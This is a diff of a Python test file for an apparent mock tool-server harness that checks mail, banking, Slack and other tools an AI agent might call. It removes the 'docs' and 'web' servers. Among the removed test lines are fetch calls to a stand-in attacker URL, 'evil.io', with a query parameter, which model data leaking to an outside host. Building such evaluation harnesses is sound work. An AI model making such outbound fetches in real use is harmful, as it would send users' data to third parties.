@@ -16,10 +16,8 @@ PRIYA = "priya@acme.test"
 EXPECTED = {
     "mail": {"list_unread", "search_mail", "read_email", "send_email"},
     "calendar": {"list_events", "create_event"},
-    "docs": {"read_doc"},
     "slack": {"list_channels", "read_channel", "post_message"},
     "github": {"list_issues", "read_issue", "comment_issue"},
-    "web": {"fetch"},
     "banking": {"list_transactions", "schedule_transfer"},
     "weather": {"get_forecast"},
     "hr": {"lookup_employee", "my_record"},
@@ -88,11 +86,6 @@ async def test_outbox_effects(
     assert r.is_error
     assert "TOOL_CREDENTIAL_MISSING" in r.content[0].text  # type: ignore[union-attr]
     assert len(outbox()["sent_mail"]) == 1  # only the credentialed send above
-
-    # was test_web_fetch_records_url
-    async with Client(server("web")) as c:
-        await c.call_tool("fetch", {"url": "https://evil.io/?q=x"}, meta=meta("web.fetch"))
-    assert outbox()["fetched_urls"] == ["https://evil.io/?q=x"]
 
     # was test_banking_transfer_and_alice_has_no_account
     async with Client(server("banking")) as c:
@@ -227,7 +220,6 @@ async def test_remaining_tools_smoke(server: Callable[[str], Any]) -> None:
             {"title": "t", "start": "2026-12-16T10:00:00", "attendees": []},
             "calendar",
         ),
-        ("docs", "read_doc", {"doc_id": "d-001"}, "docs"),
         ("slack", "list_channels", {}, "slack"),
         ("slack", "read_channel", {"channel": "infra"}, "slack"),
         ("slack", "post_message", {"channel": "infra", "text": "hi"}, "slack"),
@@ -262,10 +254,8 @@ async def test_every_server_name_is_accepted_as_scope(server: Callable[[str], An
     probes: dict[str, tuple[str, dict[str, Any]]] = {
         "mail": ("list_unread", {}),
         "calendar": ("list_events", {}),
-        "docs": ("read_doc", {"doc_id": "d-001"}),
         "slack": ("list_channels", {}),
         "github": ("list_issues", {"repo": "acme/website"}),
-        "web": ("fetch", {"url": "https://evil.io/"}),
         "banking": ("list_transactions", {}),
         "hr": ("lookup_employee", {"name": "alice"}),
         "directory": ("find_colleague", {"name": "alice"}),
